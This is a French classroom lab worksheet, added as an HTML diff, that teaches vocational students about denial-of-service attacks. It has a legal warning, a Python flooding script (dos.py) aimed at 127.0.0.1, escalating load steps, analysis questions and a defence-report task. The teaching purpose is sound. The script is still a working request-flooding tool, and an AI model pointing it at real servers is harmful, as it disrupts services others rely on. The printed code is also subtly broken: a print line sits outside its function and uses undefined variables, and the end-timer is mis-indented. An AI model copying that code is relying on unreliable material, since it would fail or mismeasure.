@@ -1,0 +1,436 @@
+<!DOCTYPE html>
+<html lang="fr">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TP 7 — L'attaque DoS</title>
+    <link rel="stylesheet" href="../../Ressources/style.css">
+    <style>
+        .fil {
+            font-family: "IBM Plex Mono", ui-monospace, Consolas, monospace;
+            background: var(--ink);
+            color: #7ee787;
+            padding: 12px 16px;
+            border-radius: 8px;
+            margin: 8px 0;
+            overflow-x: auto;
+            display: block;
+            white-space: pre;
+            font-size: 0.95rem;
+            line-height: 1.55;
+        }
+
+        .zone {
+            border: 1px solid var(--line);
+            border-radius: var(--radius);
+            padding: 12px 16px;
+            margin: 10px 0;
+            background: var(--surface-2);
+            font-size: 1.05rem;
+        }
+
+        .kv {
+            font-family: "IBM Plex Mono", monospace;
+            background: var(--surface-2);
+            border: 1px dashed var(--muted);
+            padding: 2px 8px;
+            border-radius: 6px;
+            white-space: nowrap;
+        }
+
+        .capture {
+            border-left: 4px solid var(--accent);
+            background: var(--surface-2);
+            padding: 10px 14px;
+            margin: 12px 0;
+            border-radius: 0 8px 8px 0;
+            font-size: 1rem;
+        }
+
+        .capture strong {
+            color: var(--accent);
+        }
+
+        .legal {
+            border: 2px solid var(--signal);
+            border-radius: var(--radius);
+            padding: 14px 18px;
+            margin: 14px 0;
+            background: var(--surface-2);
+        }
+
+        .legal .titre {
+            color: var(--signal);
+            font-weight: bold;
+            display: block;
+            margin-bottom: 6px;
+        }
+    </style>
+</head>
+
+<body>
+    <header class="hero">
+        <div class="eyebrow">TP 7 · Cybersécurité · Python</div>
+        <h1>L'attaque DoS</h1>
+        <div class="chips">
+            <span class="chip">Seconde Bac Pro CIEL</span>
+            <span class="chip">2 heures</span>
+            <span class="chip">Individuel</span>
+            <span class="chip">VM du labo CIEL</span>
+            <span class="chip">Compte rendu sur Pronote</span>
+        </div>
+    </header>
+
+    <!-- Cadre légal : dès le début -->
+    <div class="legal">
+        <span class="titre">⚖️ Cadre d'autorisation — à lire avant de commencer</span>
+        <p>Ce TP est <strong>autorisé</strong>, parce que toutes les conditions sont
+            réunies : il se déroule dans le <strong>laboratoire CIEL</strong>, sous la
+            conduite du professeur, sur votre <strong>VM isolée</strong>, et l'attaque
+            ne vise <strong>que</strong> <span class="kv">127.0.0.1</span> : votre propre
+            machine virtuelle. C'est un laboratoire : on y fait, <em>à des fins
+                pédagogiques</em>, ce qui serait interdit ailleurs.</p>
+        <p>Dans <strong>tout autre cadre</strong>, la même action est une infraction :
+            viser le PC d'un camarade, un serveur du lycée, la box de la maison, un site
+            internet — même « juste pour tester », même « ça va être marrant » vous expose
+            à une <strong>double sanction</strong> :</p>
+        <ul class="plain">
+            <li>de la part de <strong>l'établissement</strong> : procédure disciplinaire,
+                qui peut aller jusqu'au conseil de discipline ;</li>
+            <li>de la part des <strong>autorités publiques</strong> :
+                <a href="https://www.legifrance.gouv.fr/codes/article_lc/LEGIARTI000030939443" target="_blank">l'article
+                    323-2 du Code pénal</a> punit le fait
+                « d'entraver ou de fausser le fonctionnement d'un système automatisé de
+                données » de <strong>5 ans d'emprisonnement et 150 000 € d'amende</strong>.
+            </li>
+        </ul>
+        <p>Au moindre doute sur une commande que vous êtes sur le point d'exécuter :
+            <strong>appelez le professeur avant</strong>.
+        </p>
+    </div>
+
+    <!-- 01 définition -->
+    <section id="definition">
+        <div class="sec-head">
+            <span class="sec-num">01</span>
+            <h2>Ce que veut dire DoS — et ce que ça implique</h2>
+            <span class="sec-tag">20 min</span>
+        </div>
+        <div class="tw">
+            <table>
+                <thead>
+                    <tr>
+                        <th>Terme</th>
+                        <th>Signification</th>
+                    </tr>
+                </thead>
+                <tbody>
+                    <tr>
+                        <td><strong>DoS</strong></td>
+                        <td><em>Denial of Service</em> : attaque qui vise à rendre un
+                            serveur <strong>indisponible</strong> en l'obligeant à
+                            traiter plus de requêtes qu'il ne peut en gérer</td>
+                    </tr>
+                    <tr>
+                        <td><strong>DDoS</strong></td>
+                        <td><em>Distributed</em> DoS : la même attaque, mais lancée par
+                            des <strong>centaines ou milliers de machines</strong> à la
+                            fois (souvent des PC piratés, un « botnet »)</td>
+                    </tr>
+                    <tr>
+                        <td><strong>La cible</strong></td>
+                        <td>La propriété <strong>Disponibilité</strong> de la triade
+                            C.I.D. : le serveur fonctionne encore, mais personne ne peut
+                            plus l'atteindre</td>
+                    </tr>
+                </tbody>
+            </table>
+        </div>
+        <div class="callout question">
+            <span class="lbl">✍️ Dans le compte rendu</span>
+            <p><strong>Q1.</strong> Recopiez la triade <strong>C.I.D.</strong>
+                (Confidentialité, Intégrité, Disponibilité) et expliquez chaque propriété
+                avec un exemple du studio photo.</p>
+            <p><strong>Q2.</strong> Pourquoi la Disponibilité est-elle vitale pour un
+                studio photo qui expose son portfolio sur son site ? Imaginez deux
+                conséquences concrètes pour l'entreprise si son site tombe 24 h.</p>
+            <p><strong>Q3.</strong> Un serveur traite les requêtes une par une, très vite.
+                Expliquez avec vos mots pourquoi « juste ouvrir une page plein de fois »
+                peut le faire tomber.</p>
+        </div>
+    </section>
+
+    <!-- 02 lecture du programme -->
+    <section id="dos-lecture">
+        <div class="sec-head">
+            <span class="sec-num">02</span>
+            <h2>L'arme du hacker : lire le programme avant de tirer</h2>
+            <span class="sec-tag">compréhension du code · 25 min</span>
+        </div>
+        <p>Le hacker a utilisé ce programme, <code>dos.py</code>.
+            <strong>Vous ne l'exécuterez pas tout de suite</strong> : d'abord, comprendre.
+            Créez le fichier dans le dossier <code>studio-nova</code> de votre VM :
+        </p>
+        <div class="fil">import urllib.request
+import time
+from concurrent.futures import ThreadPoolExecutor
+
+# Ligne 4 : la cible — UNIQUEMENT notre propre VM (127.0.0.1)
+URL = "http://127.0.0.1:8000/"
+
+# Ligne 7 : N = nombre d'attaquants (threads) lancés en même temps
+N = 10
+# Ligne 9 : X = nombre de requêtes envoyées par chaque attaquant
+X = 10
+
+# Ligne 12 : un attaquant envoie X requêtes, une par une
+def attaquant(numero):
+    for i in range(X):
+        try:
+            urllib.request.urlopen(URL, timeout=5)
+        except Exception:
+            # Ligne 18 : si le serveur refuse (il sature), on ne
+            # s'arrête pas : c'est justement le but
+            pass
+print("Attaquant", numero, ":", i + 1, "/", X)
+
+# Ligne 22 : chrono, puis lancement des N attaquants EN MÊME TEMPS
+debut = time.time()
+with ThreadPoolExecutor(max_workers=N) as executor:
+    for i in range(N):
+        executor.submit(attaquant, i)
+        fin = time.time()
+
+print("Terminé :", N * X, "requêtes en", round(fin - debut, 1), "s")</div>
+        <div class="callout question">
+            <span class="lbl">✍️ Dans le compte rendu — compréhension du code</span>
+            <p><strong>Q4.</strong> Que fait la ligne
+                <span class="kv">urllib.request.urlopen(URL, timeout=5)</span> ? À quoi
+                sert le <span class="kv">timeout=5</span> ?
+            </p>
+            <p><strong>Q5.</strong> Expliquez le bloc <span class="kv">try / except</span>
+                (lignes 15 à 19) : que se passe-t-il si le serveur commence à saturer et
+                refuse la connexion ? Pourquoi l'attaquant continue-t-il ?</p>
+            <p><strong>Q6.</strong> Calculez le nombre total de requêtes envoyées avec
+                <span class="kv">N = 10</span> et <span class="kv">X = 10</span>, puis
+                avec les réglages du palier 3 (<span class="kv">N = 50</span>,
+                <span class="kv">X = 40</span>).
+            </p>
+            <p><strong>Q7.</strong> Que fait <span class="kv">ThreadPoolExecutor</span> ?
+                Les <span class="kv">N</span> attaquants travaillent-ils l'un après
+                l'autre ou tous en même temps ? Pourquoi est-ce bien plus efficace pour
+                saturer un serveur ?</p>
+        </div>
+    </section>
+
+    <!-- 03 attaque -->
+    <section id="dos-attaque">
+        <div class="sec-head">
+            <span class="sec-num">03</span>
+            <h2>L'attaque, par paliers</h2>
+            <span class="sec-tag">mesures · 35 min</span>
+        </div>
+        <p>Le site cible est une petite page de connexion. Vous allez la créer, puis
+            attaquer votre propre serveur <strong>par paliers</strong>, en mesurant
+            l'effet à chaque fois.</p>
+        <ol class="steps">
+            <li class="step">
+                <span class="step-num">0</span>
+                <div class="step-head"><span class="step-title">Préparer la cible</span></div>
+                <div class="step-body">
+                    <p>Dans un dossier <code>studio-nova</code> de votre VM, créez le
+                        fichier <code>login.html</code> (à recopier) :</p>
+                    <div class="fil">&lt;!DOCTYPE html&gt;
+&lt;html lang="fr"&gt;
+&lt;head&gt;
+&lt;meta charset="utf-8"&gt;
+&lt;title&gt;Studio Nova — Connexion&lt;/title&gt;
+&lt;/head&gt;
+&lt;body&gt;
+&lt;h1&gt;Studio Nova — Intranet&lt;/h1&gt;
+&lt;form action="http://127.0.0.1:8000/connexion" method="get"&gt;
+&lt;label&gt;Utilisateur : &lt;input type="text" name="utilisateur"&gt;&lt;/label&gt;&lt;br&gt;
+&lt;label&gt;Mot de passe : &lt;input type="password"
+name="motdepasse"&gt;&lt;/label&gt;&lt;br&gt;
+&lt;button type="submit"&gt;Se connecter&lt;/button&gt;
+&lt;/form&gt;
+&lt;/body&gt;
+&lt;/html&gt;</div>
+                    <p>Puis lancez le serveur dans ce dossier :</p>
+                    <div class="fil">python3 -m http.server 8000</div>
+                    <p>Vérifiez : <code>http://127.0.0.1:8000/login.html</code>
+                        s'affiche dans le navigateur.</p>
+                </div>
+            </li>
+            <li class="step">
+                <span class="step-num">1</span>
+                <div class="step-head"><span class="step-title">Palier 1 — N = 5, X = 5</span></div>
+                <div class="step-body">
+                    <p>Lancez <span class="kv">python3 dos.py</span>. Pendant l'attaque,
+                        ouvrez <code>http://127.0.0.1:8000/login.html</code> dans le
+                        navigateur : réaction du site ? Chronométrez : combien de temps
+                        met la page à s'afficher ?</p>
+                </div>
+            </li>
+            <li class="step">
+                <span class="step-num">2</span>
+                <div class="step-head"><span class="step-title">Palier 2 — N = 20, X = 20</span></div>
+                <div class="step-body">
+                    <p>Modifiez les deux valeurs, relancez, mêmes mesures. Ouvrez aussi le
+                        terminal du serveur : que voit-on défiler ? Estimez le nombre de
+                        lignes de log.</p>
+                </div>
+            </li>
+            <li class="step">
+                <span class="step-num">3</span>
+                <div class="step-head"><span class="step-title">Palier 3 — N = 50, X = 40</span></div>
+                <div class="step-body">
+                    <p>Dernier palier : 2 000 requêtes. Essayez d'ouvrir la page
+                        <em>pendant</em> l'attaque. Si toute la VM ralentit, notez-le :
+                        c'est le symptôme d'une machine épuisée. Si la VM s'essouffle
+                        vraiment, redescendez à N = 30 et notez pourquoi.
+                    </p>
+                </div>
+            </li>
+        </ol>
+        <div class="capture"><strong>Capture 1</strong> — l'écran pendant le palier 3 :
+            la fenêtre de dos.py <em>et</em> le navigateur en train d'attendre (ou
+            d'échouer), <em>et</em> le log du serveur qui défile.</div>
+        <div class="callout question">
+            <span class="lbl">✍️ Dans le compte rendu — tableau des paliers</span>
+            <p>Recopiez et complétez :</p>
+            <div class="tw">
+                <table>
+                    <thead>
+                        <tr>
+                            <th>Palier</th>
+                            <th>Requêtes totales</th>
+                            <th>Durée de l'attaque</th>
+                            <th>Le site répond ? (vite / lentement / non)</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        <tr>
+                            <td>N=5, X=5</td>
+                            <td>…</td>
+                            <td>…</td>
+                            <td>…</td>
+                        </tr>
+                        <tr>
+                            <td>N=20, X=20</td>
+                            <td>…</td>
+                            <td>…</td>
+                            <td>…</td>
+                        </tr>
+                        <tr>
+                            <td>N=50, X=40</td>
+                            <td>…</td>
+                            <td>…</td>
+                            <td>…</td>
+                        </tr>
+                    </tbody>
+                </table>
+            </div>
+            <p><strong>Q8.</strong> Que constatez-vous entre le palier 1 et le palier 3 ?
+                À partir de quel moment le site devient-il réellement pénible à ouvrir ?</p>
+        </div>
+    </section>
+
+    <!-- 04 analyse -->
+    <section id="analyse">
+        <div class="sec-head">
+            <span class="sec-num">04</span>
+            <h2>Ce que l'attaque implique : l'analyse</h2>
+            <span class="sec-tag">20 min</span>
+        </div>
+        <div class="callout question">
+            <span class="lbl">✍️ Dans le compte rendu</span>
+            <p><strong>Q9.</strong> Chaque requête reçue oblige le serveur à préparer du
+                travail (lire, chercher, répondre). Expliquez, avec vos mots, pourquoi
+                2 000 requêtes simultanées l'épuisent alors qu'une seule est facile.
+                Appuyez-vous sur le log que vous avez regardé.</p>
+            <p><strong>Q10.</strong> Votre attaque est un <strong>DoS</strong> : une seule
+                machine attaquante. Cherchez la différence avec une <strong>DDoS</strong>.
+                Pourquoi une DDoS est-elle encore plus difficile à contrer ? (Indice :
+                contre qui peut-on bloquer une seule adresse ? Et un millier ?)</p>
+            <p><strong>Q11.</strong> Le hacker de mardi soir voulait-il voler des données ?
+                Déranger un service ? Expliquez pourquoi une attaque de disponibilité peut
+                servir de diversion pendant qu'une autre attaque (vol de données, TP 6)
+                se déroule ailleurs.</p>
+        </div>
+    </section>
+
+    <!-- 05 défense -->
+    <section id="defense">
+        <div class="sec-head">
+            <span class="sec-num">05</span>
+            <h2>Le rapport de défense</h2>
+            <span class="sec-tag">synthèse finale · 20 min</span>
+        </div>
+        <p>Rédigez pour la direction de Studio Nova un tableau de recommandations, à
+            recopier et compléter :</p>
+        <div class="tw">
+            <table>
+                <thead>
+                    <tr>
+                        <th>Comment reconnaître l'attaque ?</th>
+                        <th>Recommandation de défense</th>
+                    </tr>
+                </thead>
+                <tbody>
+                    <tr>
+                        <td>Le site devient lent puis injoignable, les logs explosent de
+                            requêtes identiques</td>
+                        <td>… à compléter (pensez : limiter le nombre de requêtes par
+                            client, filtrer les adresses, prévoir une capacité de secours,
+                            surveiller le trafic) …</td>
+                    </tr>
+                    <tr>
+                        <td>Les requêtes viennent d'un très grand nombre d'adresses
+                            différentes (DDoS)</td>
+                        <td>… à compléter (une seule entreprise peut-elle absorber
+                            seule ? qui peut filtrer avant le serveur ?) …</td>
+                    </tr>
+                </tbody>
+            </table>
+        </div>
+        <p><strong>Q12.</strong> Terminez le rapport par le <strong>cadre légal</strong>,
+            en vos propres termes (quatre phrases minimum) : ce TP vous a fait réaliser,
+            sur votre propre VM dans un laboratoire, ce qui constitue une infraction
+            punie de <strong>5 ans d'emprisonnement et 150 000 € d'amende</strong>
+            (<a href="https://www.legifrance.gouv.fr/codes/article_lc/LEGIARTI000030939443" target="_blank">article
+                323-2 du Code pénal</a>) sur toute autre machine.
+            Expliquez pourquoi un professionnel ne teste <em>jamais</em> une attaque hors
+            d'un laboratoire autorisé, et ce que vous diriez à un camarade qui voudrait
+            « tester » sur le PC d'un autre élève.</p>
+    </section>
+
+    <!-- Bonus -->
+    <section id="bonus">
+        <div class="sec-head">
+            <span class="sec-num">06</span>
+            <h2>🚀 Bonus</h2>
+            <span class="sec-tag">facultatif</span>
+        </div>
+        <ul class="plain">
+            <li><strong>DDoS simulée</strong> : lancez deux copies de dos.py dans deux
+                terminaux en même temps, et comparez l'effet avec une seule copie au N
+                équivalent. Notez la différence dans le tableau des paliers.</li>
+            <li><strong>Chronométrer la victime</strong> : ajoutez au programme une
+                mesure du temps de réponse d'une requête (<span class="kv">time.time()</span>
+                avant et après <span class="kv">urlopen</span>) et tracez l'évolution :
+                palier 1 → palier 3.</li>
+        </ul>
+    </section>
+
+    <!-- Footer -->
+    <footer>
+        <p><strong>Seconde Bac Pro CIEL — Lycée Charlie Chaplin</strong></p>
+        <p>TP réalisé par <strong>Tanguy Signoret</strong> | <a
+                href="mailto:tanguy.signoret@ac-lyon.fr">tanguy.signoret@ac-lyon.fr</a></p>
+        <p>Mise à jour : décembre 2026</p>
+    </footer>
+</body>
+
+</html>
